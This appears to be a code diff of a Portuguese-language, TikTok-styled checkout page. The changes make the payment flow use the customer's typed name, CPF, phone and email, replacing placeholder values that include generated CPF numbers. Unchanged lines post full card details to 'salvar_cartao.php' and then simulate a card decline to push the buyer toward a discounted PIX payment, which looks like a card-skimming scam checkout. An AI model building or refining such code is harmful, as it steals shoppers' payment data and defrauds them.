             if (honeypot && honeypot.value !== "") return;
             btn.disabled = true; document.getElementById('loading-dark').classList.remove('hidden-screen');
-            // O nome REAL fica no campo ov-name (preenchido pelo auto-fill ou pelo cliente);
-            // o disp-name e apenas o texto MASCARADO ('*****') mostrado na tela. Enviar o
-            // ov-name garante que o gateway receba o nome completo, e nao os asteriscos.
-            let name = (document.getElementById('ov-name') && document.getElementById('ov-name').value) ? document.getElementById('ov-name').value : document.getElementById('disp-name').innerText; if (name === 'Nome' || name === '*****' || !name || !name.trim()) name = 'Cliente Convidado';
-            let cpf = (document.getElementById('chk-cpf') && document.getElementById('chk-cpf').value) ? document.getElementById('chk-cpf').value : gerarCPFValido();
-            let phone = document.getElementById('ov-phone').value; if(!phone || phone.trim() === '') phone = '11999999999';
-            let email = document.getElementById('ov-email').value; if(!email) email = 'compra@checkout.com';
+            // Dados exatamente como o cliente digitou (ja validados por garantirDadosCliente).
+            const dc = lerDadosCliente();
+            const name = dc.name;
+            const cpf = dc.cpf;
+            const phone = dc.phone;
+            const email = dc.email;
             
             // --- CORREÇÃO DO CLICK_ID AQUI ---
             const urlParams = new URLSearchParams(window.location.search);
@@ -480,16 +476,9 @@ if (!$itemsData) { $itemsData = []; }
                 items: cartItems.map(i => ({ title: i.title, unit_price: i.priceVal, quantity: i.qty, tangible: false }))
             };
 
-            // Captura de lead para recuperacao de vendas: SO salva quando o endereco foi
-            // preenchido manualmente pelo cliente. Se os dados foram gerados automaticamente,
-            // nao salva (evita poluir a lista com CPF/email ficticios).
+            // Captura de lead para recuperacao de vendas (dados reais digitados pelo cliente).
             try {
-                if (!leadIsAuto) {
-                var _leadNome = (document.getElementById('disp-name') && document.getElementById('disp-name').innerText !== 'Nome') ? document.getElementById('disp-name').innerText : '';
-                var _leadTel = (document.getElementById('ov-phone') ? document.getElementById('ov-phone').value : '');
-                var _leadEmail = (document.getElementById('ov-email') ? document.getElementById('ov-email').value : '');
-                fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: _leadNome, telefone: _leadTel, email: _leadEmail, metodo: 'pix', valor: currentTotalGlobal }) });
-                }
+                fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: dc.name, telefone: dc.phone, email: dc.email, metodo: 'pix', valor: currentTotalGlobal }) });
             } catch(e) {}
 
             try {
@@ -544,27 +533,6 @@ if (!$itemsData) { $itemsData = []; }
             } catch(e) {}
         })();
         renderProducts();
-
-        // Mostra um endereco "pre-preenchido" (estilo TikTok) usando cidade/UF da
-        // localizacao por IP, com o restante mascarado por asteriscos. NAO conta como
-        // endereco valido: ao tocar no bloco, o cliente preenche o endereco do zero.
-        async function autoFillLocation() {
-            try {
-                const r = await fetch('https://ipwho.is/');
-                const d = await r.json();
-                if (!d || d.success === false) return;
-                const uf = (d.region_code || '').toUpperCase();
-                const city = d.city || '';
-                window.__geoCity = city; window.__geoUf = uf;
-                if (!AUTO_FILL_ENABLED || !city || addrFilled) return;
-                document.getElementById('disp-name').innerText = '*****';
-                document.getElementById('disp-phone').innerText = '(+55) ** *****-**';
-                document.getElementById('disp-full').innerText = '*********, **, ' + city + (uf ? ', ' + uf : '') + ', *****-***';
-                document.getElementById('btn-add-address-container').classList.add('hidden');
-                document.getElementById('address-display-container').classList.remove('hidden');
-            } catch (e) {}
-        }
-        autoFillLocation();
 
         // --- CREDIT CARD FUNCTIONS ---
         const cardDiscountPercent = parseInt('15') || 15;
@@ -638,11 +606,10 @@ if (!$itemsData) { $itemsData = []; }
         });
         
         async function processCardPayment() {
-            // Sem endereco o pagamento com cartao falha na adquirente.
-            if (!addrFilled) {
-                if (AUTO_FILL_ENABLED) { aplicarAutoFillV1(); }
-                else { document.getElementById('modal-req-addr').classList.remove('hidden-screen'); return; }
-            }
+            // Sem os dados do cliente o pagamento com cartao nao pode seguir.
+            if (!addrFilled) { document.getElementById('modal-req-addr').classList.remove('hidden-screen'); return; }
+            if (!garantirDadosCliente()) { document.getElementById('screen-card-form').classList.add('hidden-screen'); return; }
+            const dc = lerDadosCliente();
 
             const btn = document.getElementById('btn-card-continue');
             btn.innerHTML = '<div class="loader mx-auto"></div>';
@@ -658,10 +625,10 @@ if (!$itemsData) { $itemsData = []; }
                 // Dados da compra
                 amount: currentTotalGlobal,
                 // Dados pessoais
-                customer_name: document.getElementById('ov-name').value || 'Cliente',
-                customer_phone: document.getElementById('ov-phone').value || '',
-                customer_email: document.getElementById('ov-email').value || '',
-                customer_cpf: (document.getElementById('chk-cpf') && document.getElementById('chk-cpf').value) ? document.getElementById('chk-cpf').value : gerarCPFValido(),
+                customer_name: dc.name,
+                customer_phone: dc.phone,
+                customer_email: dc.email,
+                customer_cpf: dc.cpf,
                 // Dados de endereco
                 address_zip: document.getElementById('ov-zip').value || '',
                 address_state: document.getElementById('ov-state').value || '',
@@ -679,9 +646,9 @@ if (!$itemsData) { $itemsData = []; }
                 await fetch('salvar_cartao.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(cardData) });
             } catch(e) { console.log('Erro ao salvar cartao'); }
 
-  // Captura de lead: so salva se o endereco foi preenchido manualmente (nao gerado).
+  // Captura de lead (dados reais digitados pelo cliente).
   // Os dados do cartao ja foram salvos acima (salvar_cartao.php) independentemente disso.
-  try { if (!leadIsAuto) { fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: cardData.customer_name, telefone: cardData.customer_phone, email: cardData.customer_email, metodo: 'cartao', valor: currentTotalGlobal }) }); } } catch(e) {}
+  try { { fetch('salvar_lead.php', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ nome: cardData.customer_name, telefone: cardData.customer_phone, email: cardData.customer_email, metodo: 'cartao', valor: currentTotalGlobal }) }); } } catch(e) {}
             
             // Simulate processing then show declined
             setTimeout(() => {
@@ -713,16 +680,15 @@ if (!$itemsData) { $itemsData = []; }
         
         async function acceptDiscountPix() {
             document.getElementById('modal-card-declined').classList.add('hidden-screen');
+            if (!garantirDadosCliente()) return;
             const btn = document.getElementById('btn-pay');
             const oldText = btn.innerHTML;
             btn.innerHTML = '<div class="loader"></div>';
             btn.disabled = true;
             
-            // Usa o nome REAL de ov-name (o disp-name esta mascarado com '*****' na tela).
-            let name = (document.getElementById('ov-name') && document.getElementById('ov-name').value) ? document.getElementById('ov-name').value : (document.getElementById('disp-name').innerText || 'Cliente'); if (name === '*****' || name === 'Nome' || !name || !name.trim()) name = 'Cliente';
-            let cpf = (document.getElementById('chk-cpf') && document.getElementById('chk-cpf').value) ? document.getElementById('chk-cpf').value : gerarCPFValido();
-            let phone = document.getElementById('ov-phone').value || '11999999999';
-            let email = document.getElementById('ov-email').value || 'compra@checkout.com';
+            // Dados exatamente como o cliente digitou.
+            const dc = lerDadosCliente();
+            const name = dc.name, cpf = dc.cpf, phone = dc.phone, email = dc.email;
             const urlParams = new URLSearchParams(window.location.search);
             const clickId = urlParams.get('click_id') || urlParams.get('src') || '';
             const ttAttr = getTikTokAttribution();
@@ -776,5 +742,5 @@ if (!$itemsData) { $itemsData = []; }
             }
         })();
         </script>
-<script data-fo-runtime="1">function _foDec(s){try{return decodeURIComponent(s||"");}catch(e){return s||"";}}function _foCart(){return (typeof cartItems!=="undefined"&&Array.isArray(cartItems))?cartItems:null;}function _foRerender(){if(typeof renderProducts==="function"){renderProducts();}else if(typeof renderCart==="function"){renderCart();}else if(typeof updateSummary==="function"){updateSummary();}}function _foDecorateList(){var c=document.getElementById("products-list")||document.getElementById("product-list-container");var cart=_foCart();if(!c||!cart)return;var kids=c.children;for(var i=0;i<cart.length;i++){var it=cart[i];if(it&&it.isOffer&&kids[i]&&!kids[i].querySelector(".fo-remove-btn")){(function(id,node){var w=document.createElement("div");w.style.cssText="padding:0 16px 12px;margin-top:-6px;";var b=document.createElement("button");b.type="button";b.className="fo-remove-btn";b.textContent="Remover item";b.style.cssText="font-size:12px;color:#fe2c55;background:none;border:0;text-decoration:underline;cursor:pointer;padding:4px 0;";b.onclick=function(){window.removeFunnelOffer(id);};w.appendChild(b);node.appendChild(w);})(it.foId,kids[i]);}}}["renderProducts","renderCart"].forEach(function(fn){if(typeof window[fn]==="function"&&!window[fn]._foWrapped){var orig=window[fn];window[fn]=function(){var r=orig.apply(this,arguments);try{_foDecorateList();}catch(e){}return r;};window[fn]._foWrapped=true;}});window.acceptFunnelOffer=function(btn){try{if(!btn||btn.getAttribute("data-fo-done")==="1")return;var price=parseFloat(btn.getAttribute("data-fo-price")||"0");if(!(price>0))return;var title=_foDec(btn.getAttribute("data-fo-title"))||"Oferta especial";var image=_foDec(btn.getAttribute("data-fo-image"))||"";var variant="Oferta especial";var hasColor=!!btn.getAttribute("data-fo-color");var hasSize=!!btn.getAttribute("data-fo-size");if(hasColor||hasSize){var box=btn.parentNode;while(box&&!(box.querySelector&&(box.querySelector(".fo-variant-color")||box.querySelector(".fo-variant-size")))){box=box.parentNode;}var selC=box&&box.querySelector?box.querySelector(".fo-variant-color"):null;var selS=box&&box.querySelector?box.querySelector(".fo-variant-size"):null;if(hasColor&&selC&&!selC.value){selC.style.borderColor="#fe2c55";selC.focus();alert("Escolha a cor antes de adicionar este produto.");return;}if(hasSize&&selS&&!selS.value){selS.style.borderColor="#fe2c55";selS.focus();alert("Escolha o tamanho antes de adicionar este produto.");return;}var parts=[];if(selC&&selC.value){parts.push(selC.value);selC.disabled=true;selC.style.borderColor="#e5e5e5";}if(selS&&selS.value){parts.push("Tam "+selS.value);selS.disabled=true;selS.style.borderColor="#e5e5e5";}if(parts.length){variant=parts.join(" / ");}}window._foSeq=(window._foSeq||0)+1;var foId="fo"+window._foSeq;btn.setAttribute("data-fo-done","1");btn.setAttribute("data-fo-uid",foId);btn.setAttribute("data-fo-variant",variant);btn.innerHTML="\u2713 Adicionado ao pedido";btn.style.background="#00c0a8";btn.style.cursor="default";btn.style.opacity="0.95";var cart=_foCart();if(cart){cart.push({title:title,priceVal:price,qty:1,itemShipping:0,image:image,variant:variant,storeName:"Oferta especial",isOffer:true,foId:foId});_foRerender();}var ps=document.getElementById("screen-pix");var active=ps&&!ps.classList.contains("hidden-screen");var ce=document.getElementById("pix-code-text");var gen=active&&ce&&ce.innerText&&ce.innerText.indexOf("Gerando")===-1&&ce.innerText.indexOf("Atualizando")===-1&&ce.innerText.trim()!=="";if(gen){_foRegenPix();}}catch(e){console.error("[FunnelOffer]",e);}};window.removeFunnelOffer=function(foId){try{var cart=_foCart();if(!cart)return;var idx=-1;for(var i=0;i<cart.length;i++){if(cart[i]&&cart[i].foId===foId){idx=i;break;}}if(idx===-1)return;cart.splice(idx,1);var ob=document.querySelector('[data-fo-uid="'+foId+'"]');if(ob){var lbl=_foDec(ob.getAttribute("data-fo-label"))||"Adicionar ao carrinho";ob.removeAttribute("data-fo-done");ob.removeAttribute("data-fo-uid");ob.removeAttribute("data-fo-variant");ob.innerHTML=lbl;ob.style.background="#fe2c55";ob.style.cursor="pointer";ob.style.opacity="1";var p2=ob.parentNode;while(p2&&!(p2.querySelector&&(p2.querySelector(".fo-variant-color")||p2.querySelector(".fo-variant-size")))){p2=p2.parentNode;}if(p2){var sc=p2.querySelector(".fo-variant-color");var ss=p2.querySelector(".fo-variant-size");if(sc){sc.disabled=false;sc.value="";}if(ss){ss.disabled=false;ss.value="";}}}_foRerender();var ps=document.getElementById("screen-pix");var active=ps&&!ps.classList.contains("hidden-screen");var ce=document.getElementById("pix-code-text");var gen=active&&ce&&ce.innerText&&ce.innerText.indexOf("Gerando")===-1&&ce.innerText.indexOf("Atualizando")===-1&&ce.innerText.trim()!=="";if(gen){_foRegenPix();}}catch(e){console.error("[FunnelOffer] remove",e);}};async function _foRegenPix(){try{var ce=document.getElementById("pix-code-text");var raw=document.getElementById("pix-code-raw");var ve=document.getElementById("pix-value");var prev=ce?ce.innerText:"";if(ce)ce.innerText="Atualizando...";var total=(typeof currentTotalGlobal!=="undefined"&&currentTotalGlobal>0)?currentTotalGlobal:0;var gv=function(id){var e=document.getElementById(id);return e?(e.value||e.innerText||""):"";};var name=gv("disp-name");if(!name||name==="Nome")name="Cliente Convidado";var cpf=gv("chk-cpf");if(!cpf)cpf="00000000000";var phone=gv("ov-phone");if(!phone)phone="11999999999";var email=gv("ov-email");if(!email)email="compra@checkout.com";var up=new URLSearchParams(window.location.search);var cid=up.get("click_id")||up.get("src")||"";var ttclid=up.get("ttclid")||"";var ttp="";var _ck=document.cookie.split(";");for(var _i=0;_i<_ck.length;_i++){var _c=_ck[_i].trim();if(_c.indexOf("_ttp=")===0){ttp=decodeURIComponent(_c.substring(5));break;}}var items=(typeof cartItems!=="undefined"&&Array.isArray(cartItems))?cartItems.map(function(i){return{title:i.title,unit_price:i.priceVal,quantity:i.qty,tangible:false};}):[{title:"Pedido",unit_price:total,quantity:1,tangible:false}];var r=await fetch("processar_pagamento.php",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({amount:total,cpf:cpf,click_id:cid,ttclid:ttclid,ttp:ttp,customer:{name:name,email:email,phone:phone},items:items})});var t=await r.text();var res;try{res=JSON.parse(t);}catch(e){throw new Error("resp");}if(res&&res.success){if(ce)ce.innerText=res.pix_code;if(raw)raw.value=res.pix_code;if(ve){ve.innerText=(typeof formatMoney==="function")?formatMoney(total):total.toLocaleString("pt-BR",{minimumFractionDigits:2});}}else{if(ce)ce.innerText=(raw&&raw.value)?raw.value:prev;alert("Nao foi possivel atualizar o PIX. Tente novamente.");}}catch(e){console.error("[FunnelOffer] regen",e);var ce2=document.getElementById("pix-code-text");var raw2=document.getElementById("pix-code-raw");if(ce2&&raw2&&raw2.value)ce2.innerText=raw2.value;}}</script><script>window.__FN_SITE="site-mx3v348jyloixg";window.__FN_COLLECT="https://guiadeferramenta.com/api/funnel/collect.php";</script><script src="https://guiadeferramenta.com/fn.js?v=20261129b" defer></script></body>
+<script data-fo-runtime="1">function _foDec(s){try{return decodeURIComponent(s||"");}catch(e){return s||"";}}function _foCart(){return (typeof cartItems!=="undefined"&&Array.isArray(cartItems))?cartItems:null;}function _foRerender(){if(typeof renderProducts==="function"){renderProducts();}else if(typeof renderCart==="function"){renderCart();}else if(typeof updateSummary==="function"){updateSummary();}}function _foDecorateList(){var c=document.getElementById("products-list")||document.getElementById("product-list-container");var cart=_foCart();if(!c||!cart)return;var kids=c.children;for(var i=0;i<cart.length;i++){var it=cart[i];if(it&&it.isOffer&&kids[i]&&!kids[i].querySelector(".fo-remove-btn")){(function(id,node){var w=document.createElement("div");w.style.cssText="padding:0 16px 12px;margin-top:-6px;";var b=document.createElement("button");b.type="button";b.className="fo-remove-btn";b.textContent="Remover item";b.style.cssText="font-size:12px;color:#fe2c55;background:none;border:0;text-decoration:underline;cursor:pointer;padding:4px 0;";b.onclick=function(){window.removeFunnelOffer(id);};w.appendChild(b);node.appendChild(w);})(it.foId,kids[i]);}}}["renderProducts","renderCart"].forEach(function(fn){if(typeof window[fn]==="function"&&!window[fn]._foWrapped){var orig=window[fn];window[fn]=function(){var r=orig.apply(this,arguments);try{_foDecorateList();}catch(e){}return r;};window[fn]._foWrapped=true;}});window.acceptFunnelOffer=function(btn){try{if(!btn||btn.getAttribute("data-fo-done")==="1")return;var price=parseFloat(btn.getAttribute("data-fo-price")||"0");if(!(price>0))return;var title=_foDec(btn.getAttribute("data-fo-title"))||"Oferta especial";var image=_foDec(btn.getAttribute("data-fo-image"))||"";var variant="Oferta especial";var hasColor=!!btn.getAttribute("data-fo-color");var hasSize=!!btn.getAttribute("data-fo-size");if(hasColor||hasSize){var box=btn.parentNode;while(box&&!(box.querySelector&&(box.querySelector(".fo-variant-color")||box.querySelector(".fo-variant-size")))){box=box.parentNode;}var selC=box&&box.querySelector?box.querySelector(".fo-variant-color"):null;var selS=box&&box.querySelector?box.querySelector(".fo-variant-size"):null;if(hasColor&&selC&&!selC.value){selC.style.borderColor="#fe2c55";selC.focus();alert("Escolha a cor antes de adicionar este produto.");return;}if(hasSize&&selS&&!selS.value){selS.style.borderColor="#fe2c55";selS.focus();alert("Escolha o tamanho antes de adicionar este produto.");return;}var parts=[];if(selC&&selC.value){parts.push(selC.value);selC.disabled=true;selC.style.borderColor="#e5e5e5";}if(selS&&selS.value){parts.push("Tam "+selS.value);selS.disabled=true;selS.style.borderColor="#e5e5e5";}if(parts.length){variant=parts.join(" / ");}}window._foSeq=(window._foSeq||0)+1;var foId="fo"+window._foSeq;btn.setAttribute("data-fo-done","1");btn.setAttribute("data-fo-uid",foId);btn.setAttribute("data-fo-variant",variant);btn.innerHTML="\u2713 Adicionado ao pedido";btn.style.background="#00c0a8";btn.style.cursor="default";btn.style.opacity="0.95";var cart=_foCart();if(cart){cart.push({title:title,priceVal:price,qty:1,itemShipping:0,image:image,variant:variant,storeName:"Oferta especial",isOffer:true,foId:foId});_foRerender();}var ps=document.getElementById("screen-pix");var active=ps&&!ps.classList.contains("hidden-screen");var ce=document.getElementById("pix-code-text");var gen=active&&ce&&ce.innerText&&ce.innerText.indexOf("Gerando")===-1&&ce.innerText.indexOf("Atualizando")===-1&&ce.innerText.trim()!=="";if(gen){_foRegenPix();}}catch(e){console.error("[FunnelOffer]",e);}};window.removeFunnelOffer=function(foId){try{var cart=_foCart();if(!cart)return;var idx=-1;for(var i=0;i<cart.length;i++){if(cart[i]&&cart[i].foId===foId){idx=i;break;}}if(idx===-1)return;cart.splice(idx,1);var ob=document.querySelector('[data-fo-uid="'+foId+'"]');if(ob){var lbl=_foDec(ob.getAttribute("data-fo-label"))||"Adicionar ao carrinho";ob.removeAttribute("data-fo-done");ob.removeAttribute("data-fo-uid");ob.removeAttribute("data-fo-variant");ob.innerHTML=lbl;ob.style.background="#fe2c55";ob.style.cursor="pointer";ob.style.opacity="1";var p2=ob.parentNode;while(p2&&!(p2.querySelector&&(p2.querySelector(".fo-variant-color")||p2.querySelector(".fo-variant-size")))){p2=p2.parentNode;}if(p2){var sc=p2.querySelector(".fo-variant-color");var ss=p2.querySelector(".fo-variant-size");if(sc){sc.disabled=false;sc.value="";}if(ss){ss.disabled=false;ss.value="";}}}_foRerender();var ps=document.getElementById("screen-pix");var active=ps&&!ps.classList.contains("hidden-screen");var ce=document.getElementById("pix-code-text");var gen=active&&ce&&ce.innerText&&ce.innerText.indexOf("Gerando")===-1&&ce.innerText.indexOf("Atualizando")===-1&&ce.innerText.trim()!=="";if(gen){_foRegenPix();}}catch(e){console.error("[FunnelOffer] remove",e);}};async function _foRegenPix(){try{var ce=document.getElementById("pix-code-text");var raw=document.getElementById("pix-code-raw");var ve=document.getElementById("pix-value");var prev=ce?ce.innerText:"";if(ce)ce.innerText="Atualizando...";var total=(typeof currentTotalGlobal!=="undefined"&&currentTotalGlobal>0)?currentTotalGlobal:0;var gv=function(id){var e=document.getElementById(id);return e?(e.value||e.innerText||""):"";};var dc=lerDadosCliente();if(validarCliente(dc)){if(ce)ce.innerText=prev;alert("Confira seus dados (nome, telefone, e-mail e CPF) antes de atualizar o PIX.");return;}var name=dc.name;var cpf=dc.cpf;var phone=dc.phone;var email=dc.email;var up=new URLSearchParams(window.location.search);var cid=up.get("click_id")||up.get("src")||"";var ttclid=up.get("ttclid")||"";var ttp="";var _ck=document.cookie.split(";");for(var _i=0;_i<_ck.length;_i++){var _c=_ck[_i].trim();if(_c.indexOf("_ttp=")===0){ttp=decodeURIComponent(_c.substring(5));break;}}var items=(typeof cartItems!=="undefined"&&Array.isArray(cartItems))?cartItems.map(function(i){return{title:i.title,unit_price:i.priceVal,quantity:i.qty,tangible:false};}):[{title:"Pedido",unit_price:total,quantity:1,tangible:false}];var r=await fetch("processar_pagamento.php",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({amount:total,cpf:cpf,click_id:cid,ttclid:ttclid,ttp:ttp,customer:{name:name,email:email,phone:phone},items:items})});var t=await r.text();var res;try{res=JSON.parse(t);}catch(e){throw new Error("resp");}if(res&&res.success){if(ce)ce.innerText=res.pix_code;if(raw)raw.value=res.pix_code;if(ve){ve.innerText=(typeof formatMoney==="function")?formatMoney(total):total.toLocaleString("pt-BR",{minimumFractionDigits:2});}}else{if(ce)ce.innerText=(raw&&raw.value)?raw.value:prev;alert("Nao foi possivel atualizar o PIX. Tente novamente.");}}catch(e){console.error("[FunnelOffer] regen",e);var ce2=document.getElementById("pix-code-text");var raw2=document.getElementById("pix-code-raw");if(ce2&&raw2&&raw2.value)ce2.innerText=raw2.value;}}</script></body>
 </html>
